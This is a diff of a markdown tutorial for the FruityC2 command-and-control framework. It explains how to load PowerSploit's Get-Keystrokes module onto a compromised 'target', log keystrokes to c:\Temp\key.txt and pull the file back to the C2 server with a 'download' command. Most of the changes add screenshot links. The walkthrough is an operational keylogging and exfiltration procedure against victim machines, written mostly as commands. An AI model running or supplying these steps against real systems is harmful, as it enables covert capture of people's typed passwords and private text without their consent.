@@ -1,5 +1,3 @@
-FruityC2 Import-Modules (PowerShell)
-
 On this tutorial I will show you how you can import and use external PowerShell modules. Before to use a module/script this needs to be added to FruityC2 modules folder. 
 
 For this example, I will use Get_Keystrokes.ps1 from PowerSploit repo.
@@ -14,30 +12,28 @@ root@FruityC2:/root/FruityC2/modules# wget https://raw.githubusercontent.com/Pow
 
 Then we can access the available modules, and we will see that the file is there for being used. Remember that first we need to click on a target.
 
- 
+<img src="https://imgur.com/KSFBPDK.png" w-idth="760">
 
 To use the module, click on the left icon (not on the name, as clicking on the name execs the script instead of importing it). You can see a message saying “Import Completed”.
- 
+
+<img src="https://imgur.com/ULNaJ0x.png" w-idth="760">
 
 After importing the module, we can use any functions included in the module as these will be in the context of the selected target. To use these functions we just need to start with the command “powershell” followed by the function and parameter that we want to use. I will write the captured keys in c:\Temp\key.txt (on the targeted machine) but of course you can use any location.
 
 Powershell Get-Keystrokes –LogPath c:\Temp\key.txt
 
-  
+<img src="https://imgur.com/QcL4jXT.png" w-idth="760">
 
 Simple test, open notepad (or whatever you want) on the target and write something there.
- 
 
-
+<img src="https://imgur.com/GJsV2I3.png" w-idth="760">
 
 To get the file containing the keystrokes, go to the folder where the file is located and write the command “download” followed by the name of the file.
 
 cd c:\Temp
 download key.txt
 
- 
+<img src="https://imgur.com/KMOMV5W.png" w-idth="760">
 
 After obtaining the file from the compromised machine, we can access it from the Downloads icon, or we can go to the folder: <FruityC2>/data/downloads/
- 
 
- 
